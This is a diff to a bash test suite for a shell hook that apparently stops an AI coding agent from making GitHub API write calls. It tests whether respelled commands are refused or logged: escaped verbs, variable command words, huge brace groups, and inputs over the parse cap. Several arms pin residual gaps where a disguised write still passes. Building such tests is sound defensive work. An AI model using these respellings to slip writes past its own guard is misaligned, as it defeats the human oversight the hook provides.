+e007_sp_arm "AC-E007-CD-SUB-READ: a whole-word variable subcommand in a read (bash, zsh) stays allowed with no row" \
+  "gh \$SUB ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-ADJ-READ: two whole-word variables opening a read (bash, zsh) stay allowed with no row" \
+  "\$x \$y ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-OKPATH: a whole-word variable command word writing to an allowlisted path (bash, zsh) stays allowed with no row" \
+  "\$G api -X POST ${E007_W_OK}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-NEAR-ARG: an expansion-bearing command word before an ordinary argument and a method-shaped flag (bash, zsh) stays allowed with no row" \
+  "\"\$PY\" script.py -X POST -d x" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-NEAR-FILE: an expansion-bearing command word before a word that only holds the subcommand's letters (bash, zsh) stays allowed with no row" \
+  "\$EDITOR api.txt" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-NEAR-PFX: an expansion-bearing command word behind a prefix word, before a method flag (bash, zsh), stays allowed with no row" \
+  "env X=1 \"\$PY\" api.py --method POST" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-NEAR-OTHER: an expansion-bearing command word that writes with another client (bash, zsh) stays allowed with no row" \
+  "\$CURL -X POST https://example.com/api" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+# Real-world lines from this repository's own tooling: reads read the same, and a write takes its plain twin's rung.
+e007_sp_arm "AC-E007-CD-RW-READ-1: a real-world read through a quoted variable command word, with a paginated filter (bash, zsh), stays allowed with no row" \
+  "\"\$GH_BIN\" api \"repos/\${REPO_SLUG}/issues/\${n}/sub_issues?per_page=100\" --paginate --jq \".[] | {kind:\\\"native\\\", epic:\${n}, number}\" 2>/dev/null || true" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-RW-READ-2: a real-world read through an unquoted variable command word inside a command substitution (bash, zsh) stays allowed with no row" \
+  "STATE_MILESTONE_STATE=\"\$(\$GH api \"repos/\${REPO_SLUG}/milestones/\${MILESTONE}\" --jq '.state' 2>/dev/null || echo \"unknown\")\"" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-RW-READ-3: a real-world paginated read through a quoted variable command word inside a command substitution (bash, zsh) stays allowed with no row" \
+  "QS_MS_TSV=\"\$(\"\$GH\" api --paginate \"repos/\$REPO/milestones?state=all&per_page=100\" --jq '.[] | [.number, .title] | @tsv' 2>/dev/null || true)\"" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_rowarm "AC-E007-CD-RW-WRITE: a real-world write through a quoted variable command word (bash, zsh) is recorded with cause unresolvable at the shipped phase and refused at enforce" \
+  "if \"\$GH_BIN\" api -X PATCH \"repos/\${REPO_SLUG}/issues/\${n}\" -f state=closed -f state_reason=completed --silent 2>/dev/null; then echo ok; fi" "shadow|unresolvable|repos/\${REPO_SLUG}/issues/\${n}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-CD-RW-WRITE-PLAIN: its plain twin takes the same rung" \
+  "if gh api -X PATCH \"repos/\${REPO_SLUG}/issues/\${n}\" -f state=closed -f state_reason=completed --silent 2>/dev/null; then echo ok; fi" "shadow|unresolvable|repos/\${REPO_SLUG}/issues/\${n}|-" "$E007_W_E" 2 1 0
+# A pair of wholly-expansion words is declined: a real-world line from this repository's tooling, a run of
+# expansion-only words ending in a continuation that opens the fast path, stays allowed, where the copy without
+# the decline records it as a possible write; and behind a verb the determination reads, a method that arrives at
+# run time is recorded as a possible write, as its plain twin is.
+E007_CD_NT="${E007_W_BASE}/cdnt"; e007_w_copy "$E007_CD_NT" '/  # respell: cd-notext$/d'
+E007_CD_NTFA="${E007_W_BASE}/cdntfa"; e007_w_copy "$E007_CD_NTFA" '/  # respell: cd-notext$/d' 's/^\( *\)case "\$egress_fq" in .*  # respell: fast-path$/\1egress_fast=gh  # respell: fast-path/'
+e007_sp_arm "AC-E007-CD-RW-ARGS: a real-world line of expansion-only words, ending in a continuation (bash, zsh), stays allowed with no row" \
+  "\"\$RETRO_RATIO\" \"\$RETRO_PRESENT\" \"\$RETRO_EXPECTED\" \"\$RETRO_NA_REASON\" \\" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-RW-ARGS-PAIR: through the copy without the decline of a wholly-expansion pair, the same line is recorded — so CD-RW-ARGS's allow is the decline's" \
+  "\"\$RETRO_RATIO\" \"\$RETRO_PRESENT\" \"\$RETRO_EXPECTED\" \"\$RETRO_NA_REASON\" \\" "$E007_CD_NT" 0 0 1
+e007_sp_rowarm "AC-E007-CD-UNDET: behind a command word only the determination reads, a method that arrives at run time (bash, zsh) is recorded as a possible write" \
+  "\$G api -X \"\$M\" ${E007_W_NO}" "shadow|method-undeterminable|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-UNDET-OFF: through the copy without the determination, the same call is allowed with no row" \
+  "\$G api -X \"\$M\" ${E007_W_NO}" "$E007_CD_OFF" 0 0 0
+e007_sp_rowarm "AC-E007-CD-UNDET-PLAIN: its plain twin is recorded as a possible write" \
+  "gh api -X \"\$M\" ${E007_W_NO}" "shadow|method-undeterminable|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-CD-QOPERAND: behind a command word only the determination reads, a read whose one quoted operand opens with an expansion (bash, zsh) is recorded as a possible write — the declared quoting limit of the possible-write cause" \
+  "\$G api -i \"\$P\" >/dev/null" "shadow|method-undeterminable|\$P|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-CD-QOPERAND-PLAIN: its plain twin takes the same rung" \
+  "gh api -i \"\$P\" >/dev/null" "shadow|method-undeterminable|\$P|-" "$E007_W_E" 2 1 0
+# The residual and the run bound.
+e007_sp_arm "AC-E007-CD-NOTEXT: two whole-word variables as the command word and the subcommand of a write (bash, zsh) stay allowed with no row (residual R-CD-NOTEXT, pinned)" \
+  "\$x \$y -X POST ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-NOTEXT-FA: through the copy whose fast path admits every command, the same command is still allowed with no row — the decline, not only the fast path, holds the residual" \
+  "\$x \$y -X POST ${E007_W_NO}" "$E007_CD_FA" 0 0 0
+e007_sp_arm "AC-E007-CD-NOTEXT-PAIR: through the copy without the decline and with its fast path open, the same command is refused — so CD-NOTEXT-FA's allow is the decline's, and the determination reads the pair" \
+  "\$x \$y -X POST ${E007_W_NO}" "$E007_CD_NTFA" 2 1 0
+_cd_r31="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 31; i++) printf " x$a api" }')"
+_cd_r32="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 32; i++) printf " x$a api" }')"
+e007_sp_arm "AC-E007-CD-RUNS-EDGE: thirty-one expansion-bearing words before the subcommand behind a prefix word and one at the head of the next segment (bash, zsh) are each read, within the bound, and the command allowed with no row" \
+  "env x${_cd_r31} ; x\$a api -X POST ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-CD-RUNS-HEAD: one more puts the head of the next segment past the bound; it is read as the verb and the write refused on day one (bash, zsh; the declared over-reading of a command past the bound)" \
+  "env x${_cd_r32} ; x\$a api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-RUNS-HEAD-PAIR: through the copy without the run bound, the same command is allowed with no row — so CD-RUNS-HEAD's refusal is the bound's" \
+  "env x${_cd_r32} ; x\$a api -X POST ${E007_W_NO}" "$E007_CD_NB" 0 0 0
+# Behind a prefix word the bound reads the same way: past it, a pair of expansion-bearing words standing
+# together is read as the verb and its subcommand, and the word after them as the path.
+_cd_d35="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 35; i++) printf " ${HOME}/{a}" }')"
+e007_sp_rowarm "AC-E007-CD-RUNS-PREFIX: thirty-five words holding a \${…} span, a slash and a brace standing together behind a prefix word (bash, zsh) pass the bound, and a later pair is read as the verb and its subcommand — recorded as a possible write at the shipped phase and refused at enforce (the declared over-reading of a command past the bound)" \
+  "env x${_cd_d35}" "shadow|method-undeterminable|\${HOME}/{a}|look-ahead" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-RUNS-PREFIX-PAIR: through the copy without the run bound, the same command is allowed with no row — so CD-RUNS-PREFIX's row is the bound's" \
+  "env x${_cd_d35}" "$E007_CD_NB" 0 0 0
+# Past the bound the decline is not applied either: in a command the fast path admits, a later line that opens
+# with two whole-word variables is read as the verb and its subcommand, and its expansion-led operand recorded.
+# Each declined line spends two of the bound's reads. A sample of one line per invocation never reaches the
+# bound, so this is the precision cost the Stage 9 GO reads.
+_cd_q16="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 16; i++) printf "\n\"$A\" \"$B\" \"$@\"" }')"
+_cd_q17="$(/usr/bin/awk 'BEGIN { for (i = 0; i < 17; i++) printf "\n\"$A\" \"$B\" \"$@\"" }')"
+e007_sp_arm "AC-E007-CD-RUNS-DECLINE-EDGE: a read behind the literal verb, then sixteen lines that each open with two whole-word variables and pass an expansion-led operand (bash, zsh), are each declined within the bound, and the command allowed with no row" \
+  "gh api repos/o/r/issues${_cd_q16}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_rowarm "AC-E007-CD-RUNS-DECLINE: one line more passes the bound, and the decline is not applied to it: it is read as the verb and its subcommand, recorded as a possible write at the shipped phase and refused at enforce (bash, zsh; the declared over-reading past the bound, a Stage 9 GO item)" \
+  "gh api repos/o/r/issues${_cd_q17}" "shadow|method-undeterminable|\$@|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-CD-RUNS-DECLINE-PAIR: through the copy without the run bound, the same command is allowed with no row — so CD-RUNS-DECLINE's row is the bound's" \
+  "gh api repos/o/r/issues${_cd_q17}" "$E007_CD_NB" 0 0 0
+
+# K8-LIVE: a write-shaped group past the old bound whose words share no text — the old-bound copy reads it as
+# written and allows it, the step expands and refuses it — at 80 and 256 KB, beside the read of the same shape.
+for _k8_kb in 80 256; do
+  _k8_a="$(/usr/bin/awk -v n="$(( _k8_kb * 1024 ))" 'BEGIN { s = "A"; while (length(s) < n) s = s s; printf "%s", substr(s, 1, n) }')"
+  e007_sp_arm "AC-E007-K8-LIVE-${_k8_kb}: a write-shaped group past the old bound, its words sharing no text, at ${_k8_kb} KB (bash), is expanded and refused on day one, where the old-bound copy allows it" \
+    "{gh,api,-X,POST,-iH${_k8_a}} ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_NG_OB" 0 0 0
+  e007_sp_arm "AC-E007-K8-LIVE-READ-${_k8_kb}: the same shape spelling a read at ${_k8_kb} KB (bash) is allowed with no row on both copies" \
+    "{gh,api,-iH${_k8_a}} repos/o/r" "$E007_W_S" 0 0 0 "$E007_NG_OB" 0 0 0
+done
+# The single-group bound's one reachable residual (R-BRACE-PAST-OPERAND): a group past it is left as written,
+# and at an operand position the words it would make can be method flags sharing their dash. Pinned as a
+# declared limit, beside the same group one alternative under the bound, which is expanded and refused.
+_k8_op_past="$(/usr/bin/awk 'BEGIN { s = "-{XPOST"; for (i = 0; i < 65537; i++) s = s ",i"; printf "%s}", s }')"
+_k8_op_at="$(/usr/bin/awk 'BEGIN { s = "-{XPOST"; for (i = 0; i < 65534; i++) s = s ",i"; printf "%s}", s }')"
+e007_sp_arm "AC-E007-K8-OPERAND-LIMIT: a method flag inside an operand brace group whose shared dash puts it past the single-group bound is left as written and allowed with no row (bash, zsh) — residual R-BRACE-PAST-OPERAND, pinned" \
+  "gh api ${E007_W_NO} ${_k8_op_past}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K8-OPERAND-AT: the same group one alternative under the bound is expanded and the write refused on day one (bash, zsh)" \
+  "gh api ${E007_W_NO} ${_k8_op_at}" "$E007_W_S" 2 1 0
+
+# K8-RATIO (R2): the read-shaped long group against a same-length control whose opening brace is a letter, as a
+# quotient of the two costs of the whole hook, on the shipped copy and on the old-bound copy, at 16, 64 and 256
+# KB, which steps by four and crosses the old bound. On each runner and in each locale the shipped quotient is
+# at most 1.25 times the old-bound copy's at each size, and grows at most 1.5 times from 16 to 256 KB. A
+# same-runner quotient cancels the base path's platform cost. Each run has its own 60 s watchdog.
+for _k8_kb in 16 64 256; do
+  e007_n_cmd $(( _k8_kb * 1024 )) '{gh,api,-iH' 'A' '} repos/o/r' "${E007_N_R}/k8r-${_k8_kb}.cmd"
+  e007_n_cmd $(( _k8_kb * 1024 )) 'xgh,api,-iH' 'A' '} repos/o/r' "${E007_N_R}/k8r-${_k8_kb}.twin"
+done
+for _k8_loc in en_US.UTF-8 C; do
+  _k8_why=""; _k8_m=""; _k8_r16=""; _k8_r256=""
+  for _k8_kb in 16 64 256; do
+    _k8_s="-1 -1 -1"; _k8_p="-1 -1 -1"
+    for _k8_cp in "$E007_W_S" "$E007_NG_OB"; do
+      /usr/bin/printf '%s' enforce > "${_k8_cp}/.claude/hooks/.mode"
+      _k8_o="$(/usr/bin/python3 -c "$E007_N_PY" "$_k8_cp" "$_k8_loc" 3 60 "${E007_N_R}/k8r-${_k8_kb}.cmd" "${E007_N_R}/k8r-${_k8_kb}.twin" 2>/dev/null)" || _k8_o="-1 -1 -1"
+      if [ "$_k8_cp" = "$E007_W_S" ]; then _k8_s="$_k8_o"; else _k8_p="$_k8_o"; fi
+    done
+    _k8_q="$(/usr/bin/awk -v a="$_k8_s" -v b="$_k8_p" 'BEGIN { split(a, x, " "); split(b, y, " ")
+      if (x[1] < 0 || y[1] < 0) { print "stopped"; exit }
+      if (x[3] != 0 || y[3] != 0) { print "refused"; exit }
+      if (x[2] <= 0 || y[2] <= 0 || y[1] <= 0) { print "unmeasured"; exit }
+      printf "%.3f %.3f", x[1] / x[2], (x[1] / x[2]) / (y[1] / y[2]) }')"
+    case "$_k8_q" in
+      stopped|refused|unmeasured) _k8_why="${_k8_why} ${_k8_kb} KB ${_k8_q};"; continue ;;
+    esac
+    _k8_m="${_k8_m} ${_k8_kb}KB=${_k8_q%% *}/${_k8_q#* }"
+    /usr/bin/awk -v q="${_k8_q#* }" 'BEGIN { exit !(q <= 1.25) }' || _k8_why="${_k8_why} at ${_k8_kb} KB the quotient over the old-bound copy's is ${_k8_q#* }, above 1.25;"
+    [ "$_k8_kb" != 16 ] || _k8_r16="${_k8_q%% *}"
+    [ "$_k8_kb" != 256 ] || _k8_r256="${_k8_q%% *}"
+  done
+  if [ -n "$_k8_r16" ] && [ -n "$_k8_r256" ]; then
+    /usr/bin/awk -v a="$_k8_r256" -v b="$_k8_r16" 'BEGIN { exit !(b > 0 && a / b <= 1.5) }' \
+      || _k8_why="${_k8_why} the quotient grows from ${_k8_r16} at 16 KB to ${_k8_r256} at 256 KB, above 1.5 times;"
+  fi
+  echo "MEASURED: AC-E007-K8-RATIO ${_k8_loc} shipped quotient/over the old-bound copy's:${_k8_m:- none}"
+  if [ -z "$_k8_why" ]; then
+    e007_d_pass "AC-E007-K8-RATIO-${_k8_loc}: the long group costs the whole hook, over a same-length control, within 1.25 times the old-bound copy's quotient at 16, 64 and 256 KB, and its own quotient grows at most 1.5 times from 16 to 256 KB"
+  else
+    e007_d_fail "AC-E007-K8-RATIO-${_k8_loc}: the long group's quotient over its control, against the old-bound copy's and across 16 to 256 KB" "$_k8_why"
+  fi
+done
+
 # e007_ng_timed <label> <arm> <shape> <pre|post> — the ratio arms on a brace group whose words share a long prefix
 # (or suffix), half the command, at 10, 20, 40 and 80 KB in both locales, against its twin, the same command
 # with the group's opening brace an ordinary letter, which the brace step leaves at once.
@@ -4831,15 +5633,128 @@ e007_sp_arm "AC-E007-SP-U9: an escaped verb inside a subshell, in an untokenizab
   "( \\gh api -X POST ${E007_W_NO} )${E007_SP_ESQ}" "$E007_W_S" 0 0 0
 e007_sp_arm "AC-E007-SP-U10: env -u X \\⏎ then an escaped verb on the next physical line, in an untokenizable command, is refused at that line's head; the shipped test alone admits it" \
   "env -u X \\${E007_SP_NL}\\gh api -X POST ${E007_W_NO}${E007_SP_ESQ}" "$E007_W_S" 2 1 0 "$E007_SP_NU" 0 0 0
+# -- K6: above the parse cap --
+#
+# Above the cap the second reader does not run, and the unparseable branch refuses an untokenizable command
+# that carries the fast path's signal and that the shipped test does not locate. On the lowered-cap copy: an
+# escaped verb is refused at every rung, as its plain spelling is (SP-U11); text carrying the signal and no
+# verb is refused with it (K6-NOVERB, the declared tightening); text carrying no signal, and tokenizable text,
+# stay allowed (K6-NEAR). The copy without the over-cap line (LCN) reads each as the hook before this release.
 _sp_why=""
 e007_w_run "$E007_SP_LC" "\\gh api -X POST ${E007_W_NO}${E007_SP_ESQ}"
-{ [ "$E007_D_EXIT" = 0 ] && [ "$E007_D_BLK" = 0 ] && [ "$E007_D_WRN" = 0 ]; } || _sp_why="${_sp_why} [lc respelled] exit=${E007_D_EXIT} refusals+${E007_D_BLK} rows+${E007_D_WRN}, want 0 +0 +0;"
+{ [ "$E007_D_EXIT" = 2 ] && [ "$E007_D_BLK" = 1 ] && [ "$E007_D_WRN" = 0 ]; } || _sp_why="${_sp_why} [lc respelled] exit=${E007_D_EXIT} refusals+${E007_D_BLK} rows+${E007_D_WRN}, want 2 +1 +0;"
+_sp_last="$(e007_d_last "${E007_SP_LC}/.claude/hooks/block-log.jsonl")"
+case "$_sp_last" in *'|BLOCK-EGRESS-007|path=unknown cause=unparseable') ;; *) _sp_why="${_sp_why} [lc respelled] the refusal reads ${_sp_last:-nothing}, want BLOCK-EGRESS-007 under the unparseable cause;" ;; esac
+e007_w_run "$E007_SP_LCN" "\\gh api -X POST ${E007_W_NO}${E007_SP_ESQ}"
+{ [ "$E007_D_EXIT" = 0 ] && [ "$E007_D_BLK" = 0 ] && [ "$E007_D_WRN" = 0 ]; } || _sp_why="${_sp_why} [lcn respelled] exit=${E007_D_EXIT} refusals+${E007_D_BLK} rows+${E007_D_WRN}, want 0 +0 +0;"
 e007_w_run "$E007_SP_LC" "${E007_SP_PLAIN}${E007_SP_ESQ}"
 { [ "$E007_D_EXIT" = 2 ] && [ "$E007_D_BLK" = 1 ] && /usr/bin/grep -q 'BLOCK-EGRESS-007' <<<"$E007_D_ERR"; } || _sp_why="${_sp_why} [lc plain] exit=${E007_D_EXIT} refusals+${E007_D_BLK}, want 2 +1;"
+e007_w_run "$E007_SP_LCN" "${E007_SP_PLAIN}${E007_SP_ESQ}"
+{ [ "$E007_D_EXIT" = 2 ] && [ "$E007_D_BLK" = 1 ]; } || _sp_why="${_sp_why} [lcn plain] exit=${E007_D_EXIT} refusals+${E007_D_BLK}, want 2 +1;"
 if [ -z "$_sp_why" ]; then
-  e007_d_pass "AC-E007-SP-U11: above a lowered parse cap the second reader locates nothing — an escaped verb in an untokenizable command is allowed — while the plain spelling is still refused (the declared cap residual, pinned)"
+  e007_d_pass "AC-E007-SP-U11: above a lowered parse cap an escaped verb in an untokenizable command is refused at every rung, under the unparseable cause, as its plain spelling is; the copy without the over-cap line allows it"
 else
-  e007_d_fail "AC-E007-SP-U11: above a lowered cap the respelled form is not located and the plain form is still refused" "$_sp_why"
+  e007_d_fail "AC-E007-SP-U11: above a lowered cap the respelled form is refused as the plain form is" "$_sp_why"
+fi
+e007_sp_arm "AC-E007-K6-NOVERB: above the lowered cap, untokenizable text carrying the fast path's signal (a backslash) and no verb is refused at every rung (the declared tightening), where the copy without the over-cap line, and the shipped copy below the cap, allow it" \
+  "echo hello${E007_SP_ESQ}" "$E007_SP_LC" 2 1 0 "$E007_SP_LCN" 0 0 0 "$E007_W_S" 0 0 0
+e007_sp_arm "AC-E007-K6-NEAR: above the lowered cap, untokenizable text carrying no signal stays allowed with no row on every copy — the over-cap line is no size limit" \
+  "echo \"it is open" "$E007_SP_LC" 0 0 0 "$E007_SP_LCN" 0 0 0 "$E007_W_S" 0 0 0
+e007_sp_arm "AC-E007-K6-NEAR-TOKENIZABLE: above the lowered cap, tokenizable text carrying a backslash and no verb is read by the walk and stays allowed with no row on every copy" \
+  "echo a\\b and more text here" "$E007_SP_LC" 0 0 0 "$E007_SP_LCN" 0 0 0 "$E007_W_S" 0 0 0
+
+# K6-TRANSPORT (T2): how a command over the cap reaches the hook. The hook reads its input whole from standard
+# input and hands it, as one argument, to an external printf, which cannot run with an argument past the host's
+# limit, so the hook exits 2 with its input-invalid tag before any rule runs. The arm finds that limit on the
+# host by bisecting the same printf under the environment the hook runs with — never a fixed size, as the limit
+# differs between runners — builds each input from a byte pipeline's filler, checks the whole input's byte length
+# before grading, and grades the limit plus 8 KiB (the tag, within a 5 s watchdog) and minus 8 KiB (no tag,
+# whether the hook exits first or the watchdog stops it). The escaped verb above the cap is graded too, and the
+# arm names the layer that refused it.
+E007_K6_R="${E007_W_BASE}/k6"; /bin/mkdir -p "$E007_K6_R"
+/usr/bin/head -c 8388608 /dev/zero | LC_ALL=C /usr/bin/tr '\0' 'a' > "${E007_K6_R}/fill"
+/usr/bin/printf '%s' enforce > "${E007_W_S}/.claude/hooks/.mode"
+_k6_cap="$(/usr/bin/sed -n 's/^readonly EGRESS_007_PARSE_CAP=\([0-9][0-9]*\)$/\1/p' "$E007_W_SRC")"
+_k6_out="$(/usr/bin/python3 -c 'import os, signal, subprocess, sys
+root, d, no, esq, cap = sys.argv[1], sys.argv[2], sys.argv[3].encode(), sys.argv[4].encode(), int(sys.argv[5])
+hook = os.path.join(root, ".claude", "hooks", "block-egress.sh")
+env = dict(os.environ, PMO_SCOPE_GUARD_ROOT=root, PMO_PLATFORM_CONFIG_ROOT=os.path.join(root, ".cfg"))
+fill = open(os.path.join(d, "fill"), "rb").read()
+def ok(n):
+    try:
+        return subprocess.run(["/usr/bin/printf", "%s", fill[:n]], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, env=env).returncode == 0
+    except OSError:
+        return False
+def build(name, cmd):
+    c, j = os.path.join(d, name + ".cmd"), os.path.join(d, name + ".json")
+    open(c, "wb").write(cmd)
+    with open(c, "rb") as i, open(j, "wb") as o:
+        subprocess.run(["/usr/bin/jq", "-j", "-c", "-Rs", "--arg", "cwd", root, "{tool_name: \"Bash\", tool_input: {command: .}, cwd: $cwd}"], stdin=i, stdout=o, check=True)
+    return j
+def run(j):
+    e = j + ".err"
+    with open(j, "rb") as i, open(e, "wb") as o:
+        p = subprocess.Popen(["/bin/bash", hook], stdin=i, stdout=subprocess.DEVNULL, stderr=o, env=env, start_new_session=True)
+        try:
+            rc = str(p.wait(timeout=5))
+        except subprocess.TimeoutExpired:
+            try:
+                os.killpg(p.pid, signal.SIGKILL)
+            except OSError:
+                pass
+            p.wait(); rc = "stopped"
+    err = open(e, "rb").read()
+    layer = "intake" if b"INPUT-INVALID" in err else ("rule" if b"BLOCK-EGRESS-007" in err else "none")
+    return rc, layer
+if not ok(1) or len(fill) != 8388608 or fill.strip(b"a"):
+    print("broken"); sys.exit(0)
+lo, hi = 1, len(fill)
+if ok(hi):
+    t = "none"
+else:
+    while hi - lo > 1:
+        m = (lo + hi) // 2
+        if ok(m):
+            lo = m
+        else:
+            hi = m
+    t = lo
+over = os.path.getsize(build("probe", b"echo ")) - 5
+res = [str(t)]
+if t != "none":
+    for name, size in (("above", t + 8192), ("below", t - 8192)):
+        j = build(name, b"echo " + fill[:size - over - 5])
+        got = os.path.getsize(j)
+        rc, layer = run(j)
+        res += [name, str(size), str(got), rc, layer]
+cmd = b"\\gh api -X POST " + no + b" ; echo " + fill[:cap] + esq
+rc, layer = run(build("overcap", cmd))
+res += ["overcap", str(len(cmd)), rc, layer]
+print(" ".join(res))' "$E007_W_S" "$E007_K6_R" "$E007_W_NO" "$E007_SP_ESQ" "${_k6_cap:-0}" 2>&1)" || _k6_out="broken ${_k6_out}"
+_k6_why=""
+read -r _k6_t _k6_a _k6_as _k6_ag _k6_ar _k6_al _k6_b _k6_bs _k6_bg _k6_br _k6_bl _k6_o _k6_ol _k6_or _k6_oy <<< "$_k6_out"
+echo "MEASURED: AC-E007-K6-TRANSPORT single-argument limit ${_k6_t:-?} bytes; the input above it at ${_k6_ag:-?} bytes reads layer ${_k6_al:-?}, below it at ${_k6_bg:-?} bytes ${_k6_bl:-?}"
+if [ "$_k6_t" = broken ] || [ -z "$_k6_cap" ]; then
+  _k6_why=" the probe could not run (${_k6_out:-no output}; cap ${_k6_cap:-unread});"
+elif [ "$_k6_t" = none ]; then
+  # No limit below 8 MiB: the escaped verb above the cap reaches the rule, which must refuse it.
+  read -r _k6_t _k6_o _k6_ol _k6_or _k6_oy <<< "$_k6_out"
+  { [ "$_k6_or" = 2 ] && [ "$_k6_oy" = rule ]; } || _k6_why="${_k6_why} with no argument limit below 8 MiB the escaped verb above the cap exits ${_k6_or:-?} at layer ${_k6_oy:-?}, want 2 at the rule;"
+else
+  [ "$_k6_as" = "$_k6_ag" ] && [ "$_k6_bs" = "$_k6_bg" ] \
+    || _k6_why="${_k6_why} a broken probe: the inputs are ${_k6_ag:-?} and ${_k6_bg:-?} bytes, want ${_k6_as:-?} and ${_k6_bs:-?};"
+  if [ -z "$_k6_why" ]; then
+    { [ "$_k6_ar" = 2 ] && [ "$_k6_al" = intake ]; } || _k6_why="${_k6_why} 8 KiB above the limit the hook exits ${_k6_ar:-?} at layer ${_k6_al:-?}, want 2 with the input-invalid tag;"
+    [ "$_k6_bl" != intake ] || _k6_why="${_k6_why} 8 KiB below the limit the hook carries the input-invalid tag;"
+  fi
+  { [ "$_k6_or" = 2 ] && { [ "$_k6_oy" = intake ] || [ "$_k6_oy" = rule ]; }; } \
+    || _k6_why="${_k6_why} the escaped verb above the cap exits ${_k6_or:-?} at layer ${_k6_oy:-?}, want 2;"
+  [ "${_k6_ol:-0}" -gt "$_k6_cap" ] 2>/dev/null || _k6_why="${_k6_why} the escaped verb's command is ${_k6_ol:-?} bytes, not above the cap;"
+fi
+if [ -z "$_k6_why" ]; then
+  e007_d_pass "AC-E007-K6-TRANSPORT: an input 8 KiB above the host's single-argument limit, found by bisection, is refused at intake with the input-invalid tag within the watchdog, one 8 KiB below it carries no tag, each input's byte length checked first; the escaped verb above the cap is refused (layer: ${_k6_oy:-?})"
+else
+  e007_d_fail "AC-E007-K6-TRANSPORT: the input around the host's single-argument limit, and the escaped verb above the cap" "$_k6_why"
 fi
 
 # ---- The ANSI-C terminator guard: no command crosses the scanner's parse boundary ----
